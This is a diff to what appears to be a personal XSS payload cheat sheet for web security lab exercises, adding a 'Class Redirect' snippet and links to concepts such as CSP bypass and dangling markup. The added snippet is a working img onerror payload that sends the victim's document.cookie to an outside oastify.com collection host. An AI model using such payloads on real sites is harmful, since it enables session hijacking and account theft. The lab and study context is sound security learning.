@@ -31,6 +31,11 @@ https://site.com/search?q=
 ```js
 <img src="x" onerror="alert('XSS')">
 ```
+
+### Class Redirect
+```html
+<img src="x" onerror="document.location='https://9u4xluzppjvrge07moeaf8fykpqge72w.oastify.com/?'+document.cookie">
+```
 ### Redirect
 ```js
 <script>document.location="https://YOUR-LAB-ID.web-security-academy.net/my-account/wcd.js"</script>
@@ -119,3 +124,7 @@ a.click()
 window.URL.revokeObjectURL(url);
 </script>
 ```
+# Concepts
+- [[CSP Bypass by FormAction]]
+- [[Dangling Markup]]
+- [[Form Injection]]
